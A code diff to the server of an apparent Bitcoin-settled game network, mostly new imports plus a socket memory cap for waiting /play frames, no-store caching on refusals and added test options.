@@ -65,14 +65,14 @@ import { addressRefusal, guardianEndpointRefusal } from './address-rules.js';   
 import { latestReleaseReader, latestUrlFrom, thresholdConfirm } from './release-latest.js';
 import { bootstrapHints, BOOTSTRAP_FORMAT } from './bootstrap-hints.js';
 import { parsePageHashes as parsePageHashesHere } from './app-bundle.js';   // kanban #4396
-import { appBundle, isHtml, PAGE_HASHES_FILE, PAGE_POINTER_FILE, parsePagePointer, sumsLine, appConfigFrontendPk, MAIN_CHECKER } from './app-bundle.js';
+import { appBundle, contentTypeOf, isHtml, PAGE_HASHES_FILE, PAGE_POINTER_FILE, parsePagePointer, sumsLine, appConfigFrontendPk, MAIN_CHECKER } from './app-bundle.js';
 import { createGatewayWatch } from './gateway-watch.js';
 import { createHeldReads, withHeldLock } from './held-read.js';
 import { heldProofHeight, heldReadWindow, heldWindowOpen, HELD_CLAIM_PK, HELD_MIN_BLOCKS_LEFT } from '../../arena-protocol/src/held-proof.js';
 import { lnv2ModuleId, federationCoins, incomingSince } from './gateway-volume.js';
 import { signGatewaySeating, standingSeating, seatingEpochAt, paidSeatsOf, provedPegInsOf, seatedFeesOf, seatingRecordFor, seatingRulesActive } from '../../arena-protocol/src/gateway-seating.js';
-import { signLiquiditySeating, standingLiquiditySeating, liquiditySeatingFrom } from '../../arena-protocol/src/liquidity-seating.js';
-import { checkLiquidityClaim, provenFreeSats } from '../../arena-protocol/src/liquidity.js';
+import { signLiquiditySeating, standingLiquiditySeating, liquiditySeatingFrom, liquidityHoldUntil, liquidityAnswersUntil } from '../../arena-protocol/src/liquidity-seating.js';
+import { checkLiquidityClaim, bareLiquidityClaim, provenFreeSats } from '../../arena-protocol/src/liquidity.js';
 import { checkGatewayClaim, gatewayLnProofRequiredAt } from '../../arena-protocol/src/gateway-claim.js';   // gatewayLnProofRequiredAt: kanban #5109
 import { capacityBandPoint, bondLockPoint, opensWith } from '../../arena-protocol/src/federation-record.js';
 import { createReserveAlarms, alarmRefusal } from './reserve-alarms.js';
@@ -84,6 +84,7 @@ import { namedClaims, namedClaimKeys, arenaLockContractId } from '../../arena-pr
 import { signerSetKey } from './named-settlement.js';
 import { capacityView, capacityPlea, bondIncentive, pressureOf, guardianWeights as capacityGuardianWeights, gatewayWeights as capacityGatewayWeights } from '../../arena-protocol/src/capacity.js';
 import { GATEWAY_MINIMUMS, GATEWAY_EPOCH_BLOCKS, pegInPastCap } from '../../arena-protocol/src/gateway-seats.js';
+import { createLiquidityClaimsKept } from './liquidity-claims-kept.js';
 import { readSeatedGateways, claimGatewayKey } from './seated-gateways.js';   // kanban #4330 step 2; #4840: claimGatewayKey
 import { priceFrontJudged } from '../../arena-protocol/src/price-front-cutover.js';
 import { addressScript, HRP_OF } from '../../arena-protocol/src/address.js';
@@ -101,7 +102,7 @@ import { blockHashOf, HEADER_BYTES } from '../../arena-protocol/src/chain.js';
 import { explorerAgrees } from '../../arena-client/src/explorer-check.js';
 import { rulesStand } from '../../arena-protocol/src/rules.js';
 import { stakeWithinCeiling, isTestNetwork, maxRoundPoolSats, attestedGrossCapSats, minCap, incomeSeatSats, INCOME_SEASON_BLOCKS } from '../../arena-protocol/src/census-health.js';
-import { pruneTranscripts, pruneRelayed, pruneUnusedRounds, readUsedRoundsSliced, PRUNE_EVERY_MS } from './transcript-prune.js';
+import { pruneTranscripts, pruneRelayed, pruneUnusedRounds, readUsedRoundsSliced, PRUNE_EVERY_MS, UNUSED_PASS_MS } from './transcript-prune.js';
 import { listingMarkOf } from './listing-mark.js';
 import { maxPlayersPerRound } from '../../arena-protocol/src/replay-budget.js';
 import { bondWeightedMedian, bondMinDefaultSats } from '../../arena-protocol/src/census-median.js';
@@ -124,10 +125,11 @@ import { displayNameFromKey } from '../../arena-protocol/src/display-name.js';
 import { donationsReadMessage, DONATIONS_READ_WINDOW_MS, SECP256K1_SPKI_PREFIX } from '../../arena-protocol/src/donations-read.js';
 import { WebSocketServer, WebSocket as WsClient } from 'ws';
 import { createP2pTunnels, carryP2p, carryApi, P2P_TUNNEL_PATHS, GUARDIAN_NEXT_PATH, GUARDIAN_API_RELAY_PATH } from './p2p-tunnel.js';
-import { siteEncodingOf, siteCompressed } from './site-compress.js';
-import { createAddressBook, announceOwn, pullAnnouncements, peerEndpointRefusal, announceAtStart } from './address-book.js';
+import { siteEncodingOf, siteCompressed, packAhead } from './site-compress.js';
+import { playersInTheWay, LEAD_MS, CLOSING_MS } from './memory-release.js';
+import { createAddressBook, announceOwn, pullAnnouncements, peerEndpointRefusal, announceAtStart, ownAdvertMs } from './address-book.js';
 import { reserveKeyCache, payeeReserveKeysAt } from './reserve-key-cache.js';
-import { reserveRefusalGate } from './reserve-refusal-gate.js';
+import { reserveRefusalGate, reserveShortage } from './reserve-refusal-gate.js';
 import { ownServices } from './own-services.js';
 import { serviceSettings } from './service-settings.js';
 import { controlsOf, installerIdOf, INSIDE } from './service-control.js';
@@ -143,6 +145,7 @@ import { createCensusKeyRun } from './census-key-run.js';
 import { createOperatorTokens, operatorUri } from './operator-tokens.js';
 import { isBackupPublication, playedOfWindow, dayMarkersOf, itemTag } from '../../arena-protocol/src/duty.js';
 import { nextToAsk, dayPostingsKept, dayDropWaits, seatedSeries } from './dup-ask.js';
+import { refillPostedAhead } from './posted-ahead-refill.js';
 import { decodeRoundContract, encodeRoundContract, contractWarnings, decodeEntryContract, publicationRelaysAreValid, custodyFieldsAreValid, roundId as roundIdOf, entryFederation } from '../../arena-protocol/src/contracts.js';
 import { revealStands, headToHeadCommit } from '../../arena-protocol/src/head-to-head.js';
 import { certifiesLockSet, LOCK_SET_WINDOW_MS, LOCK_SET_MAX_ENTRIES, lockSetViewsAllSeen, certifiedSeats } from '../../arena-protocol/src/lock-set.js';   // kanban #2561, #3257
@@ -162,6 +165,7 @@ export function bondNamesWhom(proof) {
   return advert && advert.nodePubkey instanceof Uint8Array ? toHex(advert.nodePubkey) : null;
 }
 import { lobbyListingId } from '../../arena-protocol/src/lobby-listing.js';
+import { listingBounds, listingGames, listQuestion, lobbyListHash, lobbyListId, LISTING_NEXT_MAX, LISTING_AHEAD_MAX_MS, LOBBY_LIST_FORM, LOBBY_LIST_MOST_ROWS } from '../../arena-protocol/src/lobby-list.js';
 import { listingSigner } from './listing-sign.js';
 import { decodeLobbyName, lobbyNameId } from '../../arena-protocol/src/lobby-name.js';
 import { roundEndMs, startDeadlineOf } from '../../arena-protocol/src/first-mark.js';
@@ -169,7 +173,7 @@ import { copiedRunApplies } from '../../arena-protocol/src/copied-run.js';   // 
 import { INPUTS_READ_HEADER, INPUTS_READ_SKEW_MS, inputsReadDigest, parseInputsRead } from '../../arena-protocol/src/inputs-read.js';   // kanban #4093
 import { OBJECTION_WINDOW_MS, FINAL_TOLERANCE_MS, windowsOf } from '../../arena-protocol/src/window.js';
 import { msForTicks } from '../../arena-protocol/src/tick.js';
-import { entryFeeMsat, feeBpsOf, entryFeeBpsOf } from '../../arena-protocol/src/fee.js';
+import { entryFeeMsat, feeBpsOf, entryFeeBpsOf, donationInFee } from '../../arena-protocol/src/fee.js';
 import { cancelId, BATCH_MS } from '../../arena-protocol/src/order-book.js';
 import { runsCancelReady, cancelListAnswer, carryCancelReady, cancelDecisionMs, cancelReadyCutMs } from './cancel-ready.js';   // kanban #4181, rulings #4422/#4425
 import { PEER_READ_MS } from './peer-ask.js';   // kanban #4587: a signing READY pass ends before the READY cut
@@ -183,7 +187,7 @@ import { levelDayOf, coreCandles } from '../../arena-protocol/src/day-level.js';
 import { replayInWorker } from './replay.js';   // kanban #4666: the day board replays off the seat's thread
 import { matchOf } from './match.js';
 import { matchProofId, presenceId, PRESENCE_MS } from '../../arena-protocol/src/match.js';
-import { dashboardData, dashboardHtml, keptPools, warmPools } from './dashboard.js';
+import { dashboardDataSliced, dashboardHtml, keptPools, warmPools } from './dashboard.js';
 import { season, seasonWindow, mergeSeasonAccountsSteps, mergeSignedSeasonAccounts, seasonRoundsToJson, seasonRoundsFromJson, SEASON_NETWORK_AGREE,
   SEASON_NETWORK_UNCHECKED, SEASON_DAYS_MAX, DAY_MS } from '../../arena-protocol/src/season.js';
 import { seasonRoundOf, seasonRoundsSliced, signedSeasonRoundsJsonSliced, runSliced, finalResultOf } from './season-read.js';
@@ -197,6 +201,7 @@ import { packageOf, verifyPackage, installPackage, registrationFromPackage } fro
 import { withAssetsFrom } from './plugin-assets.js';   // kanban #3975
 import { PACKAGE_FORMAT_V2 } from './plugin-check.js';   // kanban #3975
 import { playAnswer, assetIndex, ASSET_CSP, SERVED_COMMON, ownOriginCheck, clientOf, atHostingOrigin } from './hosted-client.js';   // kanban #3975, #3977
+import { playSeen, playOfRound, playersLoad } from './play-seen.js';   // kanban #7013
 import { createHostingDoors } from './hosting-doors.js';   // kanban #3976
 import { createHostingBook } from './hosting-book.js';   // kanban #3982
 import { createHostingProber, PROBER_TICK_MS } from './hosting-prober.js';   // kanban #3982
@@ -208,7 +213,7 @@ import { hostingMarkerOutput, hosterOrder, HOSTING_MISS_RANKS } from '../../aren
 import { clientSlashProofOf, slashHoldsOnClient, decodeClientSlashProof } from '../../arena-protocol/src/client-slash.js';   // kanban #3983
 import { HOSTING_VERSION as HOSTING_VERSION_3983 } from '../../arena-protocol/src/constants.js';   // kanban #3983
 import { servedHeader, parseServedHeader, SERVED_HEADER, SERVED_KIND } from '../../arena-protocol/src/served-sig.js';   // kanban #3975
-import { servedFileHeader, servedFileStands, servedOrigin, SERVED_FILE_HEADER, NO_RELEASE, servedFileProofOf, decodeServedFileProof, releaseOfTuple, servedFileOffence, servedFileInWindow,
+import { servedFileHeader, servedFileStands, servedOrigin, SERVED_FILE_HEADER, NO_RELEASE, servedFileProofOf, encodeServedFileProof, decodeServedFileProof, releaseOfTuple, servedFileOffence, servedFileInWindow,
   servedFileSlashes, SERVED_FOREIGN_FILE, SERVED_FILE_WINDOW_MS, slashClaimStands, slashPayoutDue, slashPayoutDigest, SLASH_PAYOUT_RULE, slashClaimTimeDigest, slashWindowFromMs, SLASH_CLAIM_WINDOW_MS } from '../../arena-protocol/src/served-file.js';   // kanban #4894
 import { payoutDustSats } from '../../arena-protocol/src/served-file-payout.js';   // kanban #5392
 import { createSlashClaimBook, CLAIMS_IN_REFUSAL, aloneDayPassed, SLASH_ALONE_CLOSE_BLOCKS, SLASH_CLAIMS_PER_SPEND, SLASH_CLOSE_WAIT_MS } from './served-file-claims.js';
@@ -216,7 +221,7 @@ import { createClaimWords } from './claim-words.js';
 import { createSlashCensus } from './served-file-census.js';
 import { createPocketLocked, createStatementSeeker, createAskDoor } from './pocket-locked.js';
 import { createTicketSeats } from './ticket-seats.js';
-import { pocketTicketAsk, pocketTicketsOfClaim, pocketTicketRateLimit, pocketTicketHeard } from './pocket-door.js';   // kanban #4895
+import { pocketTicketAsk, pocketTicketsOfClaim, pocketTicketRateLimit, pocketTicketHeard, rateCallerOf } from './pocket-door.js';   // kanban #4895
 import { pocketProbePass } from './pocket-probe.js';   // spec ruling #5239 R2
 import { pocketTicketToJson, pocketLockedDigest } from '../../arena-protocol/src/pocket.js';   // spec ruling #5239 B
 import { runsPocketRule } from '../../arena-protocol/src/constants.js';   // kanban #4895: protocol 42
@@ -231,6 +236,7 @@ import { createMarketEarnings } from './market-earnings.js';
 import { stepLog } from './step-log.js';
 import { createTxRecord, timingMessage } from './tx-record.js';
 import { createEcashExchange } from './ecash-exchange.js';
+import { exchangeFederations } from './exchange-federations.js';
 import { seatExchangeKeeperFromEnv } from './exchange-liquidity.js';
 import { checkNetworkPackage, checkNetworkUpdate, networkPackageOf } from './network-check.js';
 import { readInvite } from './invite.js';
@@ -256,6 +262,7 @@ import { createHalts, createGuardianHaltSigner, wsSessionCount, silentFederation
 import { encodeGuardianHaltObservation } from '../../arena-protocol/src/halt-proof.js';
 import { reserveMembersOf } from './reserve-members.js';
 import { stageDecision, signReleaseAnswer, createStageBook, verifiedAnswer } from './update-stage.js';
+import { createSettleBackoff } from './settle-backoff.js';
 import { createAttestedSweep } from './attested-sweep.js';
 import { produceSpentSet, publishSpentSet } from './spent-set-producer.js';
 import { verifySchnorrKept, verifyEd25519Kept, keptVerifierOf } from './verified.js';
@@ -282,7 +289,10 @@ import { bondCliFrom } from './add-bond-wallet.js';
 import { createHoldWatch, holdsOfOwnBond } from './hold-return.js';
 import { createSlashStarter } from './slash-start-run.js';
 import { createProofJudge } from './proof-judge.js';
-import { chosenOf, overEntries, runsFirst, tableReading, coreForRound, joinAuditRuns, readAuditRun, settledEntries, slashLosses } from './arbiter.js';
+import { roundContractCheck, templateReader } from './round-contract.js';
+import { chosenOf, overEntries, runsFirst, tableReading, coreForRound, joinAuditRuns, readAuditRun, settledEntries, slashLosses, resultOfRun } from './arbiter.js';
+import { askForfeitReason, checkForfeitReason, forfeitReasonHere, forkAtSeats, forfeitVerdict, noneDigest, reasonOnly, FORFEIT_REASON_BYTES } from './forfeit-reason.js';
+import { inItsTurn } from './slash-turn.js';
 import { createSlashRelease } from './slash-release-run.js';
 import { whereScanned } from './slash-starts.js';
 import { entriesAsRead, entryProofsOf } from './slash-held-run.js';
@@ -293,13 +303,13 @@ import { SOURCE_ENTRIES } from '../../arena-protocol/src/market-sources.js';
 import { CLOCKS as FEDERATION_CLOCKS, bondLapseOf } from '../../arena-protocol/src/federation-slash.js';
 import { NETWORK_ID_REGTEST, NETWORK_ID_TESTNET4 } from '../../arena-protocol/src/genesis-ids.js';
 import { hostOf, payoutAddressRefusal, lnurlPublicFetch } from './public-fetch.js';
-import { WinningsSend, sendPlanToJson, decodeNamedResendList } from './winnings-send.js';
+import { WinningsSend, sendPlanToJson, decodeNamedResendList, NAMED_RESEND_MEMBER_BYTES } from './winnings-send.js';
 import { PLAN_ASK, SEND_PLAN_ASK_HEADER, sendPlanAskHeaders, checkSendPlanAsk } from './send-plan-ask.js';
 import { objectionWindowAllowed, mediansAllBonds, timesByRoundClock } from '../../arena-protocol/src/constants.js';   // kanban #1398
 import { settledListDigest } from '../../arena-protocol/src/settled-list.js';   // kanban #2108, #2123
-import { TYPE_SETTLEMENT_ACK, TYPE_CHECKPOINT, TYPE_INPUT_BATCH, TYPE_SIGNED_INPUT_BATCH, SIGNED_INPUT_BATCH_WIRE_BYTE, TYPE_HALT_ABANDONED_PROOF, STAKE_NOT_SEEN, takesAnyFederation, networkOf, TYPE_RERUN_RESULT, TYPE_AUDIT_SLASH_PROOF, TYPE_ABANDONED_PROOF, TYPE_THEFT_PROOF, TYPE_BOUND_PROOF, SUPPORTED_PROTOCOL_VERSIONS, GATEWAY_SEAT_VERSION, LIQUIDITY_VERSION, PRESSURE_WEIGHT_VERSION, AUDITOR_VERSION, seatingRulesEpochOf, runsTwoZeroRule } from '../../arena-protocol/src/constants.js';
+import { TYPE_SETTLEMENT_ACK, TYPE_CHECKPOINT, TYPE_INPUT_BATCH, TYPE_SIGNED_INPUT_BATCH, SIGNED_INPUT_BATCH_WIRE_BYTE, TYPE_HALT_ABANDONED_PROOF, STAKE_NOT_SEEN, takesAnyFederation, bindsHandout, networkOf, TYPE_RERUN_RESULT, TYPE_AUDIT_SLASH_PROOF, TYPE_ABANDONED_PROOF, TYPE_THEFT_PROOF, TYPE_BOUND_PROOF, SUPPORTED_PROTOCOL_VERSIONS, GATEWAY_SEAT_VERSION, LIQUIDITY_VERSION, PRESSURE_WEIGHT_VERSION, AUDITOR_VERSION, seatingRulesEpochOf, runsTwoZeroRule } from '../../arena-protocol/src/constants.js';
 import { splitSigned, decodeCheckpoint, checkpointId, encodeCheckpoint, joinSigned } from '../../arena-protocol/src/checkpoint.js';
-import { MAX_SIGNED_INPUT_BATCH_BYTES, decodeInputBatch, splitSignedBatch, signedBatchFrame, batchId } from '../../arena-protocol/src/batch.js';
+import { MAX_SIGNED_INPUT_BATCH_BYTES, decodeInputBatch, splitSignedBatch, signedBatchFrame, isSignedBatchFrame, batchId } from '../../arena-protocol/src/batch.js';
 import { SIGNED_CHECKPOINT_BYTES } from '../../arena-protocol/src/checkpoint.js';
 import { TAG, TYPE_CHECKPOINT_RECEIPT, PRESENCE_VERSION, noQuorumGoesToRerun, TWO_ZERO_VERSION } from '../../arena-protocol/src/constants.js';
 import { TYPE_TRANSCRIPT as TYPE_TRANSCRIPT_BYTE } from '../../arena-protocol/src/constants.js';   // kanban #2242
@@ -354,9 +364,14 @@ export function offerReceiptTo(peer, receiptBytes, { timeoutMs = 3000 } = {}) {
 export const MAX_FRAME_BYTES = Math.max(
   MAX_SIGNED_INPUT_BATCH_BYTES, SIGNED_CHECKPOINT_BYTES, SIGNED_RECEIPT_BYTES);
 import { CLOSED, relayRowCost } from './store.js';
-import { Round, MARK_LAG_TICKS as DAY_MARK_LAG_TICKS, noteNextblockGames, lockClaimHolds, refusedLockOwnId, LOCKLESS_CAP, H2H_FULL_LOCK, ENTRY_PROOF, LOCKLESS_HOLD_MS, TRANSCRIPT_BATCH_MAX_BYTES, playerCausedRefusal, DONATIONS_LISTED } from './round.js';
+import { Round, lastFirstMarkMs, MARK_LAG_TICKS as DAY_MARK_LAG_TICKS, noteNextblockGames, lockClaimHolds, refusedLockOwnId, LOCKLESS_CAP, H2H_FULL_LOCK, ENTRY_PROOF, LOCKLESS_HOLD_MS, TRANSCRIPT_BATCH_MAX_BYTES, playerCausedRefusal, DONATIONS_LISTED } from './round.js';
 // kanban #2707: the largest signed batch frame the store could ever take - its type byte, the batch, its signature
 const SIGNED_BATCH_FRAME_MAX_BYTES = 1 + TRANSCRIPT_BATCH_MAX_BYTES + 64;
+// kanban #6411: WHAT MAY WAIT BEHIND THE /play FRAME BEING ANSWERED before the seat stops reading that socket - its bytes, its frames, and
+// the bytes of all sockets together (past that, a socket with any frame waiting is not read on). Nothing is dropped: the socket is read
+// again when its queue is empty. A wait itself (a first mark asked about at the peers) used to keep every later frame in memory, uncharged.
+const PLAY_WAITING_BYTES = 256 * 1024, PLAY_WAITING_FRAMES = 128, PLAY_WAITING_ALL_BYTES = 8 * 1048576;
+let playWaitingAll = 0;
 import { Verifier, peerEntryVoid } from './verify.js';
 import { Ghosts } from './ghosts.js';
 import { gameLive } from './game-live.js';
@@ -397,8 +412,9 @@ import { decodeTranscript, checkTranscript, transcriptHash as hashOfTranscriptOb
 import { federationIsBonded } from '../../arena-protocol/src/federation.js';
 import { hostedPlugins, hostOneMore, pluginForRound, advertisedAppsCheck, payoutRuleOfRound, runLengthFitsAsync, noteRunLength, setDayLevelSource } from './plugins.js';
 import { lateGames, askAgain, updateRefusals } from './late-games.js';
-import { gameMarkets, gameMarketSweep, heldOutcomes, gameVoidOf, gameEvidenceOf, attestedTable, marketFinalityOf, marketStateOf, marketDeadlineOf, VALUE_HELD_OUTCOME, DEADLINE_VOID_GRACE_MS } from './game-market.js';
-import { isHeadToHead, marketOfRound, isGameMarket, isScalar, isDrawnAttest } from '../../arena-protocol/src/manifest.js';
+import { gameMarkets, gameMarketSweep, heldOutcomes, gameVoidOf, gameEvidenceOf, attestedTable, marketFinalityOf, marketStateOf, marketDeadlineOf, VALUE_HELD_OUTCOME, DEADLINE_VOID_GRACE_MS, takeLateOutcome, lateOutcomeOpen } from './game-market.js';
+import { createLateOutcomes, askOutcomeHeld, lateProof, saidNotHeld, outcomeHeldAnswer, LATE_EXPIRY_MARGIN_BLOCKS } from './late-outcome.js';   // kanban #7117
+import { isHeadToHead, marketOfRound, isGameMarket, isScalar, isDrawnAttest, isAttested } from '../../arena-protocol/src/manifest.js';
 import { decodeValueAttestation, valueAttestationStands, valueAttestationBodyId, isValueAttestationBytes } from '../../arena-protocol/src/scalar.js';
 import { encodeManifest, decodeManifest, gameIdOf, manifestStands, developerSigned, continuesFamily, MARKET_SOURCE_KIND, RESULT_TYPE } from '../../arena-protocol/src/manifest.js';
 import { gameTypeOf, gameInfoStands } from '../../arena-protocol/src/game-info.js';
@@ -451,8 +467,8 @@ import { Dkg, runAgainIn, DEAL_SIG_HEADER, KEY_EPOCH_MOST } from './dkg.js';
 import { KEY_EPOCH_SHORT_MS as KEY_EPOCH_SHORT_DEFAULT_MS, KEY_EPOCH_HEADER, KEY_EPOCH_OPEN_HEADER, parseOpenEpoch, keyEpochToJoin, keyEpochTrigger } from './key-epochs.js';
 import { reserveEpochId, decodeContribution, epochId as plainEpochId } from '../../arena-protocol/src/dkg.js';
 import { createEarlyReseat } from './early-reseat-seat.js';   // kanban #4455, #4470
-import { reservesEntryExpected, entryFeeBpsForRound, entryPaysReserves } from '../../arena-protocol/src/reserves.js';
-import { reserveFigures, verifyPeerReserveRow, slashReserveRows, RESERVES_LAST, RESERVES_ALL_LISTED } from './reserve-book.js';
+import { reservesEntryExpected, entryFeeBpsForRound, entryPaysReserves, paysReserves } from '../../arena-protocol/src/reserves.js';
+import { reserveFigures, keptGameIds, verifyPeerReserveRow, slashReserveRows, RESERVES_LAST, RESERVES_ALL_LISTED } from './reserve-book.js';
 import { createFundingBook } from './funding-book.js';
 import { LB_SCOPE } from '../../arena-protocol/src/leaderboard-payout.js';
 import { leaderboardWindow, leaderboardWinners } from '../../arena-protocol/src/leaderboard-winners.js';
@@ -638,6 +654,8 @@ const RELAY_SLASH_ACCUSED_MOST = Number(process.env.ARENA_RELAY_SLASH_ACCUSED_MO
 // TCP reads of at most 64 KiB per message and its API requests are small, so P2P_MESSAGE_MOST (4 MiB, ARENA_P2P_MESSAGE_MOST) is plenty.
 const WS_BUDGET = Number(process.env.ARENA_WS_BUDGET) > 0 ? Number(process.env.ARENA_WS_BUDGET) : 8 * 1024 * 1024;
 const WS_MESSAGE_MS = Number(process.env.ARENA_WS_MESSAGE_MS) > 0 ? Number(process.env.ARENA_WS_MESSAGE_MS) : 15000;
+/** The last instant a Date holds (ms): a time past it cannot be printed (kanban #7173). */
+const DATE_LAST_MS = 8_640_000_000_000_000n;
 const P2P_MESSAGE_MOST = Number(process.env.ARENA_P2P_MESSAGE_MOST) > 0 ? Number(process.env.ARENA_P2P_MESSAGE_MOST) : 4 * 1024 * 1024;
 const wsMessages = messageBudget({ total: WS_BUDGET, perAddress: Math.floor(WS_BUDGET / 2), reserve: Math.max(1024 * 1024, Math.floor(WS_BUDGET / 4)), messageMs: WS_MESSAGE_MS });
 // AND ONE NODE DOES NOT FILL IT OVER MANY ROUNDS (kanban #2055, #2073, refute 3 of #1532: the cap was per accused PER ROUND only. A seat
@@ -700,7 +718,8 @@ const bytes = (res, code, body) => {
 };
 const text = (res, code, msg) => {
   if (code >= 400) res.arenaWhy = msg;                 // the door's refusal, for its [steps] line (kanban #1068)
-  res.writeHead(code, { 'content-type': 'text/plain', ...CORS });
+  // A REFUSAL IS NOT KEPT (kanban #6050, devnet 2026-12-22: a browser kept one 429 and gave it back to every retry, the game never loaded)
+  res.writeHead(code, { 'content-type': 'text/plain', ...(code >= 400 ? { 'cache-control': 'no-store' } : {}), ...CORS });
   res.end(msg + '\n');
 };
 
@@ -1040,24 +1059,8 @@ export function playerBalance({ entry, best, won, settled, nobodyWon, minScore }
   return { result: 'lost', netMsat: String(-BigInt(entry.stakeMsat)) };
 }
 
-/** kanban #2783: the most rounds of one series one GET /rounds names, and the furthest its `ahead` reaches (120 h). */
-export const LISTING_NEXT_MAX = 64;
-export const LISTING_AHEAD_MAX_MS = 120n * 3600000n;
-/**
- * WHAT A GET /rounds LISTS (kanban #2783, feedback #082: next=10000 or ahead=8760h held a seat over 30 s - every kept row is signed and its
- * committees asked): `aheadMs` (null: no `ahead`) at most LISTING_AHEAD_MAX_MS - the 72 h a series is held, with room - and `perSeries` (null:
- * every round) at most LISTING_NEXT_MAX. A bare listing keeps `bareNext` a series (#742). Larger values read as the bound, malformed ones as not
- * given (a huge or malformed `ahead` threw before). The full listing - `all=1`, or `ahead` alone - stays what it was: every held round, its rows
- * signed once a window and shared by every ask in that window, built in slices so the seat keeps answering (rounds-listing-yields).
- */
-export function listingBounds(params, bareNext = 8) {
-  const aheadRaw = params.get('ahead'), nextRaw = params.get('next');
-  const asked = aheadRaw === null ? null : /^\d{1,15}h$/.test(aheadRaw) ? BigInt(aheadRaw.slice(0, -1)) * 3600000n : /^\d{1,18}$/.test(aheadRaw) ? BigInt(aheadRaw) : null;
-  const aheadMs = asked === null ? null : asked > LISTING_AHEAD_MAX_MS ? LISTING_AHEAD_MAX_MS : asked;
-  const bare = nextRaw === null && aheadRaw === null && params.get('all') !== '1';
-  const perSeries = bare ? bareNext : nextRaw !== null && /^\d+$/.test(nextRaw) ? Math.min(LISTING_NEXT_MAX, Number(nextRaw.slice(0, 6))) : null;
-  return { aheadMs, perSeries };
-}
+// what a GET /rounds lists and its bounds (kanban #2783): in lobby-list.js, so a page can name its question as the seat does (kanban #6940)
+export { listingBounds, LISTING_NEXT_MAX, LISTING_AHEAD_MAX_MS };
 
 // Harness overrides that change agreement, admission, or which destinations a seat may contact.
 // main checks before opening the store. Embedded seats use their actual chain over the process setting.
@@ -1079,7 +1082,8 @@ const ruleSwitches = [
 // throwaway T federation, which runs on testnet4), refused on mainnet and on an unnamed network.
 // kanban #5413: ARENA_DUP_DROP (#742) drops real duplicate day postings on every live testnet4 seat, so it is a testnet switch,
 // not a devnet-only one (in the devnet list a testnet4 seat refused to start)
-const testnetSwitches = ['ARENA_FUNDING_SCHEDULE', 'ARENA_DUP_DROP'];
+// kanban #6976: ARENA_RESERVE_MOVES=1 opens the reserve's moves, which are held without it
+const testnetSwitches = ['ARENA_FUNDING_SCHEDULE', 'ARENA_DUP_DROP', 'ARENA_RESERVE_MOVES'];
 export function checkRuleSwitches(env, chain) {
   const network = chain ? String(chain).replace(/^bitcoin-/, '') : env.ARENA_DONATION_NETWORK;
   if (network === 'regtest' || network === 'devnet') return;
@@ -1098,6 +1102,8 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   unsignedRevealGames = UNSIGNED_REVEAL_GAMES,
   // THE NEWEST RELEASE'S READER (release-latest.js), for a test; none given, the Arena site's, checked with the installer's release key
   latestRelease: givenLatestRelease = null,
+  // how long after the start the files players load are packed (site-compress.js packAhead); a test waits less
+  packAheadAfterMs = 5000,
   // THE GENESIS THIS SEAT BINDS CONTRACTS TO, for a test: none given, the chain's own (genesisFor)
   genesis: givenGenesis = null,
   // WSS FROM THE NODE ITSELF (spec §25.3,: "Node software SHOULD make certificate provisioning a first-class setup
@@ -1203,6 +1209,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   dayLevel = false,
   // §15 AT THE DOOR (ALL-BUT-MIN-1727): how often the walk-away door is swept; on wherever the node closes its own rounds.
   doorSweepMs = closeAtEnd ? 5000 : 0,
+  // kanban #7651: rounds that start at or after this moment (ms) have the start door sign only once no seat takes a first mark any more
+  // (round.js lastFirstMarkMs). One moment for all seats, past the end of the roll that brings it: no committee then has doors of both kinds
+  doorLineFromMs = Number(process.env.ARENA_DOOR_LINE_FROM_MS) || 0,
   // THE SERIES THIS NODE WRITES AHEAD (NODE72-1131): series templates (arena-protocol/src/series.js `seriesTemplate`), each
   // round of which from now to now + 72 h is opened in this node's store and listed - again every `seriesEveryMs`.
   series = [], seriesEveryMs = 60000,
@@ -1214,6 +1223,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   gridSeriesFile = null,
   // THE ROUND STORE'S CLOCK, when a caller must set it before anything reads it (a series is written at start). Unset: the wall clock.
   roundClock = null,
+  makeListingSigner = listingSigner,   // a test's own signer, to see what an asker gets while it stands still (kanban #6940)
   // THE SIGNER NODES' ADVERTISEMENTS, by round (Map node key hex -> advert), so a slash
   // proof names each accused signer node's own bond. Defaults to this node's census.
   advertsFor = null,
@@ -1253,6 +1263,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // A TEST AID, as the finality option above is: one more reason this node refuses to offer a round - contract -> why or null.
   // Production names none; the live reasons are the series and the donation set in force.
   refusedFor = null,
+  reserveKeyGiven = null,                      // A TEST AID: federation hex -> the reserve key (or null) the pauses for a missing one read, instead of this seat's own search (kanban #6943)
   // A LOCK THAT ENTERED NOTHING GOES BACK this long after its round's entries closed (kanban #593): the time an entry
   // handed in at the close still takes to reach every seat
   unenteredGraceMs = Number(process.env.ARENA_UNENTERED_GRACE_MS || 120000),
@@ -1388,10 +1399,14 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // applies GATEWAY_FEE_MAX_REFERENCE on null. A test's stand-in federation names its own (payoutFeeMaxGiven).
   const payoutFeeMaxOf = typeof payoutFeeMaxGiven === 'function' ? payoutFeeMaxGiven
     : (fid) => { try { const r = fedRecords && fedRecords.recordOf(fid); return (r && r.record && r.record.gatewayFeeMax) || null; } catch { return null; } };
+  // null: no seating of that epoch is held; undefined (kanban #6978): it is, and its gateways are not read yet (a restarted seat reads the old epochs last)
   const seatedGatewaysOf = typeof seatedGatewaysGiven === 'function' ? seatedGatewaysGiven
-    : (fid, epoch) => { const k = seatedGateways.get(`${String(fid).toLowerCase()}:${epoch}`); return k ? k.seated : null; };
+    : (fid, epoch) => { const at = `${String(fid).toLowerCase()}:${epoch}`, k = seatedGateways.get(at); return k ? k.seated : gatewaySeatings.has(at) ? undefined : null; };
   // THE LIQUIDITY SEATINGS (§23A.10): the same, for the providers and their weights
   const liquiditySeatings = new Map(), ownLiquiditySeatings = new Map();
+  // THE PROVIDERS' SIGNED CLAIMS A GUARDIAN HOLDS FOR AN EPOCH'S LIST (ruling #6983 2): epoch -> Map(node hex -> claim), the newest of each; served to the
+  // other guardians (GET /liquidity-claim?held=<epoch>), so a provider that reached one of them is on every list
+  const liquidityClaimsHeld = new Map();
   const anchorGate = departureAnchorGate !== undefined ? departureAnchorGate
